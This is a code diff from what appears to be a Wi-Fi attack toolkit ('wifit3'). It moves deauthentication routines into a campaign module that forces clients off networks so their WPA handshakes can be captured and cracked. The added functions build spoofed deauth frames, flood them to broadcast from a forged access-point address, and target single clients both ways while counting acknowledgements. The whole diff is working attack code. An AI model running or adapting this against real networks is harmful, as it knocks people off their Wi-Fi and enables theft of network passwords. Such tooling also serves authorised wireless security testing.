@@ -11,13 +11,17 @@ from __future__ import annotations
 
 import asyncio
 import logging
+from dataclasses import dataclass
 from typing import Optional
 
 from wifit3.campaigns.eviltwin.campaign import csa_target_channel
 from wifit3.crack.handshake import PSK_CAPTURE_AKMS, crackable_captures
 from wifit3.dot11.csa import build_csa_beacon
+from wifit3.dot11.deauth import build_deauth, deauth_nav_bytes
+from wifit3.dot11.mac import BROADCAST_MAC, str_to_mac
 from wifit3.dot11.pmf import PmfPosture
 from wifit3.models import AccessPoint
+from wifit3.wlan.interface import WlanInterface
 
 from . import treelog
 from .campaign import Campaign
@@ -29,6 +33,70 @@ BCAST_COUNT = 20         # broadcast-deauth frames at the end of each round
 SETTLE_SEC = 6.0         # wait after a burst for the provoked handshake to land
 CSA_COUNT = 16           # CSA beacons per burst
 CSA_GAP_SEC = 0.104      # ~one beacon interval (100 TU) between CSA beacons
+
+
+@dataclass
+class DeauthResult:
+    """Per-direction TX-ACK tally for a client-directed de-auth (see ``deauth_client``)."""
+    client_acks: int = 0
+    client_sent: int = 0
+    ap_acks: int = 0
+    ap_sent: int = 0
+    measured: bool = False
+
+    @property
+    def total_acked(self) -> int:
+        return self.client_acks + self.ap_acks
+
+    @property
+    def total_sent(self) -> int:
+        return self.client_sent + self.ap_sent
+
+
+async def deauth_broadcast(iface: WlanInterface, ap_bssid: str, count: int = 20) -> int:
+    """Spray AP→broadcast de-auth frames. The caller has this card tuned to the AP's channel."""
+    ap_bssid = ap_bssid.lower()
+    ap_mac = str_to_mac(ap_bssid)
+    frame = build_deauth(BROADCAST_MAC, ap_mac, ap_mac, 7, duration=deauth_nav_bytes("ff:ff:ff:ff:ff:ff"))
+    logger.info("Injecting broadcast de-auth (%dx) on CH %d from %s",
+                count, iface.current_channel, ap_bssid)
+    for _ in range(count):
+        await iface.send_no_wait(frame)
+        await asyncio.sleep(0.01)
+    return count
+
+
+async def deauth_client(iface: WlanInterface, ap_bssid: str, client_bssid: str,
+                        rounds: int = 10) -> DeauthResult:
+    """De-auth one client both ways, tallying how many frames each endpoint ACKed.
+
+    AP->Client frames are ACKed by the CLIENT (the ACK's RA is the AP MAC we spoofed as
+    sender); Client->AP frames are ACKed by the AP (RA = the client MAC we spoofed)."""
+    ap_bssid = ap_bssid.lower()
+    client_bssid = client_bssid.lower()
+    ap_mac = str_to_mac(ap_bssid)
+    cl_mac = str_to_mac(client_bssid)
+    client_deauth = build_deauth(cl_mac, ap_mac, ap_mac, 7, duration=deauth_nav_bytes(client_bssid))
+    ap_deauth = build_deauth(ap_mac, cl_mac, ap_mac, 7, duration=deauth_nav_bytes(ap_bssid))
+    logger.info("Injecting client de-auth (%dx pairs) on CH %d: %s <-> %s",
+                rounds, iface.current_channel, ap_bssid, client_bssid)
+
+    res = DeauthResult(measured=True)
+    await iface.enable_rx_acks()
+    try:
+        for _ in range(rounds):
+            landed_c = await iface.send_until_ack(client_deauth)
+            res.client_sent += 1
+            if landed_c:
+                res.client_acks += 1
+            landed_a = await iface.send_until_ack(ap_deauth)
+            res.ap_sent += 1
+            if landed_a:
+                res.ap_acks += 1
+            await asyncio.sleep(0.01)
+    finally:
+        await iface.disable_rx_acks()
+    return res
 
 
 class DeauthCampaign(Campaign):
@@ -124,15 +192,15 @@ class DeauthCampaign(Campaign):
                         if self.stopped or self._new_capture():
                             break
                         self.log(f"Deauthing client [cyan]{mac}[/cyan]…")
-                        res = await iface.deauth_client(self.target.bssid, mac, rounds=BURST_ROUNDS)
+                        res = await deauth_client(iface, self.target.bssid, mac, rounds=BURST_ROUNDS)
                         self.client_sent += res.total_sent
                         self.client_acks += res.total_acked
                         await self._settle()
                     if self.stopped or self._new_capture():
                         break
                     self.log("Deauthing [cyan]broadcast[/cyan]…")
-                    self.bcast_sent += await iface.deauth_broadcast(self.target.bssid,
-                                                                    count=BCAST_COUNT)
+                    self.bcast_sent += await deauth_broadcast(iface, self.target.bssid,
+                                                              count=BCAST_COUNT)
                     await self._settle()
                 if self.stopped or self._new_capture() or csa is None:
                     continue
